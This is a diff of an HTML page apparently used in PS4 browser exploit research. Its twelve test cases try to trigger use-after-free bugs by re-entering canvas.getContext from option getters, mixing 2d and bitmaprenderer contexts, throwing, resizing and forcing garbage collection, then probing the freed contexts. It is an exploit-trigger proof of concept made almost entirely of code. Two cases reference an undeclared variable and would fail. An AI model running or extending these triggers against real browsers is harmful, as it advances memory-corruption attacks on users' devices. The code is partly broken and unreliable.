@@ -1,187 +1,434 @@
-
 <!DOCTYPE html>
 <html>
 <head>
 <meta charset="utf-8">
-<title>PS4 Canvas Reentrancy Lifecycle Tests</title>
+<title>PS4 Canvas Reentrancy UAF Tests</title>
 <style>
-body { font-family: sans-serif; }
-button { padding: 9px; margin: 4px; }
-pre {
-    white-space: pre-wrap;
-    overflow-wrap: anywhere;
-    background: #eee;
-    color: #111;
-    padding: 10px;
-}
+body { font-family: monospace; font-size: 12px; margin: 8px; background:#222; color:#eee; }
+button { padding:5px 9px; margin:2px; font-size:11px; cursor:pointer;
+         background:#444; color:#fff; border:1px solid #666; }
+button:hover { background:#555; }
+#log { white-space:pre-wrap; overflow-wrap:anywhere; background:#111; color:#0f0;
+       padding:10px; max-height:700px; overflow-y:auto; border:1px solid #333;
+       font-family:monospace; font-size:11px; }
+.info { color:#999; font-size:11px; }
 </style>
 </head>
 <body>
-
-<h3>Canvas Reentrancy + Lifecycle</h3>
-
-<button onclick="run('A')">A - Reset width (2D)</button>
-<button onclick="run('B')">B - Reset height (2D)</button>
-<button onclick="run('C')">C - Reset both (2D)</button>
-<button onclick="run('D')">D - Reset width (bitmaprenderer)</button>
-
-<pre id="log">Select a test.</pre>
-
+<h3>PS4 Canvas Reentrancy — UAF Attempt Tests</h3>
+<p class="info">
+Rode um teste por vez. Cada teste cria um canvas novo e tenta provocar UAF via:
+mismatch de tipo (2d↔bitmaprenderer), exceção no getter de opção, redimensionamento
+durante reentrância, getContext aninhado e pressão de GC.
+<br>Observe: crash, exceções inesperadas, <code>outer</code> devolvendo contexto novo
+(em vez de null), <code>inner.canvas</code> virando null, <code>getImageData</code>
+retornando pixels errados.
+</p>
+<div id="buttons"></div>
+<pre id="log">Pronto. Selecione um teste.</pre>
 <script>
+(function () {
+"use strict";
+
 function gc() {
     function gcRec(n) {
-        if (n < 1)
-            return {};
+        if (n < 1) return {};
         var temp = { i: "ab" + i + (i / 100000) };
         temp += "foo";
         gcRec(n - 1);
     }
-
-    for (var i = 0; i < 10000; i++)
-        gcRec(10);
+    for (var i = 0; i < 10000; i++) gcRec(10);
 }
 
-function log(value) {
-    document.getElementById("log").textContent += value + "\n";
+var logEl = document.getElementById("log");
+function log(msg) {
+    logEl.textContent += msg + "\n";
+    logEl.scrollTop = logEl.scrollHeight;
 }
 
-function name(ctx) {
+function ctxName(ctx) {
+    if (ctx === null) return "null";
+    if (ctx === undefined) return "undefined";
+    try { return ctx.constructor.name; } catch (e) { return "ERR:" + e.message; }
+}
+
+function makeCanvas() {
+    var c = document.createElement("canvas");
+    c.width = 300; c.height = 150;
+    return c;
+}
+
+function observeAfter(ctx, label) {
+    if (!ctx) { log("  [" + label + "] null"); return; }
+    log("  [" + label + "] ctor: " + ctxName(ctx));
     try {
-        return ctx ? ctx.constructor.name : "null";
-    } catch (e) {
-        return "unknown";
-    }
+        var c = ctx.canvas;
+        log("  [" + label + "] canvas: " + (c ? c.width + "x" + c.height : "null"));
+    } catch (e) { log("  [" + label + "] canvas EXC: " + e); }
+    try {
+        ctx._probe = Math.random();
+        log("  [" + label + "] prop write OK");
+    } catch (e) { log("  [" + label + "] prop write EXC: " + e); }
+    try { log("  [" + label + "] prop read: " + ctx._probe); }
+    catch (e) { log("  [" + label + "] prop read EXC: " + e); }
+    try {
+        if (typeof ctx.fillRect === "function") {
+            ctx.fillStyle = "#ff0000";
+            ctx.fillRect(0, 0, 10, 10);
+            log("  [" + label + "] fillRect OK");
+        }
+    } catch (e) { log("  [" + label + "] fillRect EXC: " + e); }
+    try {
+        if (typeof ctx.getImageData === "function") {
+            var img = ctx.getImageData(0, 0, 1, 1);
+            log("  [" + label + "] getImageData: rgba(" +
+                img.data[0] + "," + img.data[1] + "," +
+                img.data[2] + "," + img.data[3] + ")");
+        }
+    } catch (e) { log("  [" + label + "] getImageData EXC: " + e); }
+    try {
+        if (typeof ctx.transferFromImageBitmap === "function") {
+            try {
+                ctx.transferFromImageBitmap(null);
+                log("  [" + label + "] transfer(null) OK");
+            } catch (e) {
+                log("  [" + label + "] transfer(null) EXC: " + e.name);
+            }
+        }
+    } catch (e) { log("  [" + label + "] transfer EXC: " + e); }
 }
 
-function run(test) {
-    document.getElementById("log").textContent = "";
+function runTest(name, fn) {
+    logEl.textContent = "";
+    log("=== " + name + " ===");
+    log("Time: " + new Date().toISOString());
+    try { fn(); } catch (e) { log("FATAL: " + (e && e.stack ? e.stack : e)); }
+    log("=== " + name + " END ===");
+}
 
-    var canvas = document.createElement("canvas");
-    canvas.width = 300;
-    canvas.height = 150;
+/* ---------- TESTES ---------- */
 
-    var outerType = test === "D" ? "bitmaprenderer" : "2d";
-    var innerType = outerType;
-
-    var innerContext = null;
-    var outerContext = null;
-    var getterCalls = 0;
-    var reentered = false;
-
-    log("TEST: " + test);
-    log("OUTER TYPE: " + outerType);
-    log("INITIAL SIZE: " + canvas.width + "x" + canvas.height);
-
-    var settings = {};
-
-    Object.defineProperty(settings,
-        test === "D" ? "alpha" : "desynchronized", {
-        get: function() {
-            getterCalls++;
-            log("GETTER CALLED: " + getterCalls);
-
-            if (!reentered) {
-                reentered = true;
-
-                log("REENTRY START");
-
-                innerContext = canvas.getContext(innerType);
-
-                log("INNER CONTEXT: " + name(innerContext));
-
-                gc();
-                log("GC BEFORE RESET COMPLETED");
-
-                if (test === "A" || test === "D") {
-                    canvas.width = 400;
-                }
-
-                if (test === "B") {
-                    canvas.height = 200;
-                }
-
-                if (test === "C") {
-                    canvas.width = 400;
-                    canvas.height = 200;
-                }
-
-                log("SIZE AFTER RESET: " +
-                    canvas.width + "x" + canvas.height);
-
-                log("REENTRY END");
+function uaf1() {
+    log("2d inner -> bitmaprenderer outer (mismatch)");
+    var canvas = makeCanvas(), inner = null, outer = null, calls = 0;
+    var opts = {
+        get alpha() {
+            calls++;
+            if (calls === 1 && !inner) {
+                inner = canvas.getContext("2d");
+                log("  inner 2d: " + ctxName(inner));
             }
-
             return true;
         }
-    });
-
-    log("OUTER getContext START");
-
-    try {
-        outerContext = canvas.getContext(outerType, settings);
-        log("OUTER getContext RETURNED");
-    } catch (e) {
-        log("OUTER EXCEPTION: " + e);
-    }
-
-    log("GETTER CALLS: " + getterCalls);
-    log("REENTRY: " + reentered);
-    log("INNER: " + name(innerContext));
-    log("OUTER: " + name(outerContext));
-    log("SAME OBJECT: " + (innerContext === outerContext));
-
-    var current = null;
-
-    try {
-        current = canvas.getContext(outerType);
-        log("CURRENT: " + name(current));
-        log("CURRENT === INNER: " + (current === innerContext));
-        log("CURRENT === OUTER: " + (current === outerContext));
-    } catch (e) {
-        log("CURRENT ERROR: " + e);
-    }
-
-    try {
-        log("INNER CANVAS ACCESS: " +
-            !!(innerContext && innerContext.canvas));
-    } catch (e) {
-        log("INNER ACCESS ERROR: " + e);
-    }
-
-    try {
-        log("OUTER CANVAS ACCESS: " +
-            !!(outerContext && outerContext.canvas));
-    } catch (e) {
-        log("OUTER ACCESS ERROR: " + e);
-    }
-
-    try {
-        if (innerContext &&
-            typeof innerContext.fillRect === "function") {
-            innerContext.fillStyle = "#ff0000";
-            innerContext.fillRect(0, 0, 30, 30);
-            log("INNER DRAW: OK");
-        }
-    } catch (e) {
-        log("INNER DRAW ERROR: " + e);
-    }
-
-    try {
-        if (outerContext &&
-            typeof outerContext.fillRect === "function") {
-            outerContext.fillStyle = "#0000ff";
-            outerContext.fillRect(30, 30, 30, 30);
-            log("OUTER DRAW: OK");
-        }
-    } catch (e) {
-        log("OUTER DRAW ERROR: " + e);
-    }
-
+    };
+    try { outer = canvas.getContext("bitmaprenderer", opts);
+          log("  outer: " + ctxName(outer)); }
+    catch (e) { log("  outer EXC: " + e); }
+    log("  same: " + (inner === outer));
     gc();
-    log("FINAL GC COMPLETED");
-    log("TEST FINISHED");
+    observeAfter(inner, "inner post-GC");
+    try { log("  canvas 2d now: " + ctxName(canvas.getContext("2d"))); }
+    catch (e) { log("  canvas 2d EXC: " + e); }
+    try { log("  canvas br now: " + ctxName(canvas.getContext("bitmaprenderer"))); }
+    catch (e) { log("  canvas br EXC: " + e); }
 }
-</script>
 
+function uaf2() {
+    log("bitmaprenderer inner -> 2d outer (mismatch)");
+    var canvas = makeCanvas(), inner = null, outer = null, calls = 0;
+    var opts = {
+        get alpha() {
+            calls++;
+            if (calls === 1 && !inner) {
+                inner = canvas.getContext("bitmaprenderer");
+                log("  inner br: " + ctxName(inner));
+            }
+            return true;
+        }
+    };
+    try { outer = canvas.getContext("2d", opts);
+          log("  outer: " + ctxName(outer)); }
+    catch (e) { log("  outer EXC: " + e); }
+    log("  same: " + (inner === outer));
+    gc();
+    observeAfter(inner, "inner post-GC");
+}
+
+function uaf3() {
+    log("2d inner + throw -> 2d outer");
+    var canvas = makeCanvas(), inner = null, calls = 0;
+    var opts = {
+        get alpha() {
+            calls++;
+            if (calls === 1 && !inner) {
+                inner = canvas.getContext("2d");
+                log("  inner 2d: " + ctxName(inner));
+            }
+            throw new Error("boom");
+        }
+    };
+    try { var o = canvas.getContext("2d", opts);
+          log("  outer: " + ctxName(o)); }
+    catch (e) { log("  outer EXC: " + e); }
+    gc();
+    observeAfter(inner, "inner post-GC");
+    try { log("  canvas 2d now: " + ctxName(canvas.getContext("2d"))); }
+    catch (e) { log("  canvas 2d EXC: " + e); }
+}
+
+function uaf4() {
+    log("2d inner + throw -> bitmaprenderer outer");
+    var canvas = makeCanvas(), inner = null, calls = 0;
+    var opts = {
+        get alpha() {
+            calls++;
+            if (calls === 1 && !inner) {
+                inner = canvas.getContext("2d");
+                log("  inner 2d: " + ctxName(inner));
+            }
+            throw new Error("boom");
+        }
+    };
+    try { var o = canvas.getContext("bitmaprenderer", opts);
+          log("  outer: " + ctxName(o)); }
+    catch (e) { log("  outer EXC: " + e); }
+    gc();
+    observeAfter(inner, "inner post-GC");
+    try { log("  after br: " + ctxName(canvas.getContext("bitmaprenderer"))); }
+    catch (e) { log("  br EXC: " + e); }
+    try { log("  after 2d: " + ctxName(canvas.getContext("2d")) +
+              " same:" + (canvas.getContext("2d") === inner)); }
+    catch (e) { log("  2d EXC: " + e); }
+}
+
+function uaf5() {
+    log("bitmaprenderer inner + throw -> 2d outer");
+    var canvas = makeCanvas(), inner = null, calls = 0;
+    var opts = {
+        get alpha() {
+            calls++;
+            if (calls === 1 && !inner) {
+                inner = canvas.getContext("bitmaprenderer");
+                log("  inner br: " + ctxName(inner));
+            }
+            throw new Error("boom");
+        }
+    };
+    try { var o = canvas.getContext("2d", opts);
+          log("  outer: " + ctxName(o)); }
+    catch (e) { log("  outer EXC: " + e); }
+    gc();
+    observeAfter(inner, "inner post-GC");
+}
+
+function uaf6() {
+    log("bitmaprenderer inner + throw -> bitmaprenderer outer");
+    var canvas = makeCanvas(), inner = null, calls = 0;
+    var opts = {
+        get alpha() {
+            calls++;
+            if (calls === 1 && !inner) {
+                inner = canvas.getContext("bitmaprenderer");
+                log("  inner br: " + ctxName(inner));
+            }
+            throw new Error("boom");
+        }
+    };
+    try { var o = canvas.getContext("bitmaprenderer", opts);
+          log("  outer: " + ctxName(o)); }
+    catch (e) { log("  outer EXC: " + e); }
+    gc();
+    observeAfter(inner, "inner post-GC");
+}
+
+function uaf7() {
+    log("2d + redimension + br outer");
+    var canvas = makeCanvas(), inner = null, calls = 0;
+    var opts = {
+        get alpha() {
+            calls++;
+            if (calls === 1 && !inner) {
+                inner = canvas.getContext("2d");
+                log("  inner 2d: " + ctxName(inner));
+                canvas.width = 400; canvas.height = 200;
+                log("  redim: " + canvas.width + "x" + canvas.height);
+            }
+            return true;
+        }
+    };
+    try { var o = canvas.getContext("bitmaprenderer", opts);
+          log("  outer: " + ctxName(o)); }
+    catch (e) { log("  outer EXC: " + e); }
+    gc();
+    observeAfter(inner, "inner post-GC");
+}
+
+function uaf8() {
+    log("2d + redimension + throw -> br outer");
+    var canvas = makeCanvas(), inner = null, calls = 0;
+    var opts = {
+        get alpha() {
+            calls++;
+            if (calls === 1 && !inner) {
+                inner = canvas.getContext("2d");
+                log("  inner 2d: " + ctxName(inner));
+                canvas.width = 400;
+                log("  redim: " + canvas.width);
+            }
+            throw new Error("boom");
+        }
+    };
+    try { var o = canvas.getContext("bitmaprenderer", opts);
+          log("  outer: " + ctxName(o)); }
+    catch (e) { log("  outer EXC: " + e); }
+    gc();
+    observeAfter(inner, "inner post-GC");
+}
+
+function uaf9() {
+    log("reentrância aninhada");
+    var canvas = makeCanvas(), inner = null, deeper = null, calls = 0;
+    var opts = {
+        get alpha() {
+            calls++;
+            if (calls === 1 && !inner) {
+                inner = canvas.getContext("2d");
+                log("  inner 2d: " + ctxName(inner));
+                try {
+                    deeper = canvas.getContext("bitmaprenderer", {
+                        get alpha() { log("  deeper getter"); return true; }
+                    });
+                    log("  deeper: " + ctxName(deeper));
+                } catch (e) { log("  deeper EXC: " + e); }
+            }
+            return true;
+        }
+    };
+    try { var o = canvas.getContext("2d", opts);
+          log("  outer: " + ctxName(o)); }
+    catch (e) { log("  outer EXC: " + e); }
+    log("  inner===outer: " + (inner === outer));
+    gc();
+    observeAfter(inner, "inner post-GC");
+    observeAfter(deeper, "deeper post-GC");
+}
+
+function uaf10() {
+    log("múltiplos getters reentrando");
+    var canvas = makeCanvas();
+    var iA = null, iD = null, iW = null;
+    var calls = { alpha: 0, desync: 0, willRead: 0 };
+    var opts = {
+        get alpha() {
+            calls.alpha++;
+            if (!iA) { iA = canvas.getContext("2d");
+                       log("  alpha: 2d " + ctxName(iA)); }
+            return true;
+        },
+        get desynchronized() {
+            calls.desync++;
+            if (!iD) { iD = canvas.getContext("2d");
+                       log("  desync: 2d same=" + (iD === iA)); }
+            return true;
+        },
+        get willReadFrequently() {
+            calls.willRead++;
+            if (!iW) { iW = canvas.getContext("2d");
+                       log("  willRead: 2d same=" + (iW === iA)); }
+            return true;
+        }
+    };
+    try { var o = canvas.getContext("2d", opts);
+          log("  outer: " + ctxName(o)); }
+    catch (e) { log("  outer EXC: " + e); }
+    log("  calls: alpha=" + calls.alpha + " desync=" + calls.desync +
+        " willRead=" + calls.willRead);
+    log("  iA===iD===iW: " + (iA === iD && iD === iW));
+    gc();
+    observeAfter(iA, "iA post-GC");
+}
+
+function uaf11() {
+    log("stress: 100 ciclos");
+    var survivors = [];
+    for (var i = 0; i < 100; i++) {
+        try {
+            var c = makeCanvas();
+            var inner = null;
+            var opts = {
+                get alpha() {
+                    if (!inner) inner = c.getContext("2d");
+                    throw new Error("x");
+                }
+            };
+            try { c.getContext("bitmaprenderer", opts); } catch (e) {}
+            if (i < 10) survivors.push(inner);
+        } catch (e) { log("  iter " + i + " EXC: " + e); }
+    }
+    log("  done, " + survivors.length + " survivors");
+    gc();
+    for (var j = 0; j < survivors.length; j++) {
+        observeAfter(survivors[j], "survivor[" + j + "]");
+    }
+}
+
+function uaf12() {
+    log("transfer during reentrance + throw");
+    var canvas = makeCanvas(), inner = null, calls = 0;
+    var opts = {
+        get alpha() {
+            calls++;
+            if (calls === 1 && !inner) {
+                inner = canvas.getContext("bitmaprenderer");
+                log("  inner br: " + ctxName(inner));
+                try {
+                    inner.transferFromImageBitmap(null);
+                    log("  transfer(null) OK");
+                } catch (e) { log("  transfer(null) EXC: " + e.name); }
+            }
+            throw new Error("boom");
+        }
+    };
+    try { var o = canvas.getContext("bitmaprenderer", opts);
+          log("  outer: " + ctxName(o)); }
+    catch (e) { log("  outer EXC: " + e); }
+    log("  same: " + (inner === outer));
+    gc();
+    observeAfter(inner, "inner post-GC");
+}
+
+/* ---------- BOTÕES ---------- */
+
+var TESTS = [
+    ["UAF-1: 2d→br mismatch",    uaf1],
+    ["UAF-2: br→2d mismatch",    uaf2],
+    ["UAF-3: 2d+throw→2d",       uaf3],
+    ["UAF-4: 2d+throw→br",       uaf4],
+    ["UAF-5: br+throw→2d",       uaf5],
+    ["UAF-6: br+throw→br",       uaf6],
+    ["UAF-7: 2d+redim→br",       uaf7],
+    ["UAF-8: 2d+redim+throw→br", uaf8],
+    ["UAF-9: nested reentrance", uaf9],
+    ["UAF-10: multi getters",    uaf10],
+    ["UAF-11: stress 100x",      uaf11],
+    ["UAF-12: transfer+throw",   uaf12]
+];
+
+var container = document.getElementById("buttons");
+TESTS.forEach(function (t) {
+    var b = document.createElement("button");
+    b.textContent = t[0];
+    b.onclick = function () { runTest(t[0], t[1]); };
+    container.appendChild(b);
+});
+
+var clearBtn = document.createElement("button");
+clearBtn.textContent = "Clear log";
+clearBtn.style.background = "#633";
+clearBtn.onclick = function () { logEl.textContent = ""; };
+container.appendChild(clearBtn);
+
+})();
+</script>
 </body>
 </html>
